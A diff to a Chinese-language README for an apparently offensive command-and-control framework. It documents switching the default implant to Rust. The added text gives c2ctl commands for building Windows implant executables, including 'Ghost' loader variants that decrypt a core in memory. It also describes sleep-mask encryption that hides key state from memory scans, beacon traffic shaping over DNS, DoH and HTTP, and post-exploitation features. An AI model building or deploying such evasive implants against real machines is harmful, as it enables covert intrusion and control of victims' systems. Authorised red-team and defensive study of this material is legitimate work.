@@ -2135,7 +2135,7 @@ PYTHONPATH=sdk/python python -m cyberstrike events --since 0 --limit 5
 #   c.run_task("<session_id>", "linux.whoami", {}, timeout=30, raise_on_error=True)
 ```
 
-## Rust Workhorse 快速验证（Phase 1–2 完成 + Phase 3 第一批 Blob/OOB）
+## Rust Workhorse 快速验证（Phase 1–4 完成，默认植入体已切换为 Rust）
 
 ```bash
 # 工具链：Rust stable（Windows GNU target）需要带 libgcc_eh 的 MinGW-w64（如 WinLibs）；
@@ -2143,9 +2143,19 @@ PYTHONPATH=sdk/python python -m cyberstrike events --since 0 --limit 5
 cargo test --manifest-path implant/workhorse-rs/Cargo.toml --locked
 cargo build --release --manifest-path implant/workhorse-rs/Cargo.toml --locked
 
-# 通过 c2ctl 构建 Rust 载荷（默认仍为 go；Rust 支持 HTTP/WS/TCP/DoH/DNS 载体、代理、心跳工作时段、塑形与 Blob/OOB 大结果）
-./bin/c2ctl build --listener <listener_id> --implant-lang rust --goos windows --goarch amd64 \
+# 默认植入体已切换为 Rust：c2ctl build / BuildFactory / Web build & preflight 未指定语言时构建 Rust Workhorse；
+# 保留回退：--implant-lang go 或环境变量 CYBERSTRIKE_IMPLANT_LANG=go
+./bin/c2ctl build --listener <listener_id> --goos windows --goarch amd64 \
   --out rust-agent.exe --sleep 1 --jitter 10
+./bin/c2ctl build --listener <listener_id> --implant-lang go --out go-agent.exe
+# Rust 支持 HTTP/WS/TCP/DoH/DNS/pipe 载体、代理、心跳工作时段、塑形与 Blob/OOB 大结果
+# Ghost 裁剪档（--features ghost，裁剪 Pivot/RELAY/命名管道服务端与 P2P 监听）与 Windows amd64 原生 Ghost 包装：
+./bin/c2ctl build --listener <listener_id> --ghost --out ghost-agent.exe
+./bin/c2ctl build --listener <listener_id> --ghost-native --out ghost-native.exe
+# 睡眠掩码：空闲睡眠前以 XChaCha20-Poly1305 封装客户端密钥/序列/ring 缓存并清零原始状态，唤醒恢复；
+# Ghost feature 下 4 切片睡眠并在 ≥5s 时按切片轮换掩码密钥（Windows VirtualLock 锁定临时密钥）
+# 自动化 Rust e2e（需 cargo 与主机链接器；默认跳过，Windows/Linux amd64 主机）：
+CYBERSTRIKE_RUST_E2E=1 go test ./tests/e2e -run TestRustWorkhorseDefaultBuildSmoke -count=1 -v
 
 # 信标级塑形（直连 HTTP/WS）与边缘 L1（HTTP/WS）：先发布监听器活跃 Profile
 ./bin/c2ctl profile publish --listener <listener_id> --id direct-sync --version 1 --file profiles/example-saas-telemetry.json
@@ -2170,7 +2180,7 @@ cargo build --release --manifest-path implant/workhorse-rs/Cargo.toml --locked
 go test ./... -count=1   # Go 服务端/构建回归仍保持
 ```
 
-> 边界：Rust 已支持 edge L1 / beacon shaping（HTTP/WS）、塑形金丝雀探测、Blob/OOB 大结果与 `TrafficPolicy.blob_kbps` 字节限速，Pivot/Relay/PTY（Windows ConPTY 实测、Linux 仅交叉编译）与 P2P 监听（TCP/RELAY/Windows 命名管道），Bytecode VM、BOF（COFF + Beacon API + 子进程隔离）、BOF-PE 内存加载与全部内置后渗透能力；Ghost 与 sleepmask/VirtualLock 仍在后续 Rust 阶段，`--ghost` 会被明确拒绝；Linux 端目前仅做 `cargo check` 交叉元数据检查。
+> 边界：Rust 为默认植入体，已覆盖 edge L1 / beacon shaping（HTTP/WS）、塑形金丝雀探测、Blob/OOB 大结果与 `TrafficPolicy.blob_kbps` 字节限速，Pivot/Relay/PTY（Windows ConPTY 实测、Linux 仅交叉编译）与 P2P 监听（TCP/RELAY/Windows 命名管道），Bytecode VM、BOF（COFF + Beacon API + 子进程隔离）、BOF-PE 内存加载、全部内置后渗透能力、sleepmask/VirtualLock（客户端密钥状态与 ring 缓存密封、Ghost 切片轮换、Windows `VirtualLock`）以及 `--features ghost`/`--ghost-native`（经 `internal/ghostbuild` 包装 Rust PE 核心；Ghost 档 `linux.p2p_listen` 返回不可用）。Go Workhorse 保留为 `--implant-lang go` 兼容回退，未删除；现有 `tests/e2e` 的 Go 用例显式指定 `--implant-lang go`。Linux 端目前仅做 `cargo check` 交叉元数据检查与 Windows 主机上的自动化 Rust e2e 实跑，未在 Linux 实机运行。
 
 ## 本地 Wine 运行环境
 
@@ -2210,7 +2220,7 @@ go test ./tests/e2e -run 'TestM2WindowsNamedPipeP2P|TestM2GhostStage0NativeLoade
 
 ```bash
 # 需 Windows amd64 目标与 mingw-w64 gcc（或 --ghost-cc / CYBERSTRIKE_GHOST_CC）
-# 单文件 native Ghost：Stage-0 -> 内存 Stage-1 -> 解密的 Go Ghost 核心
+# 单文件 native Ghost：Stage-0 -> 内存 Stage-1 -> 解密的 Ghost 核心（默认 Rust，--implant-lang go 回退 Go）
 ./bin/c2ctl build --listener <listener_id> --goos windows --goarch amd64 \
   --ghost-native --ghost-bind-env TARGET_ENV=winlab-123 \
   --sleep 6 --jitter 0 --out ./ghost-native.exe
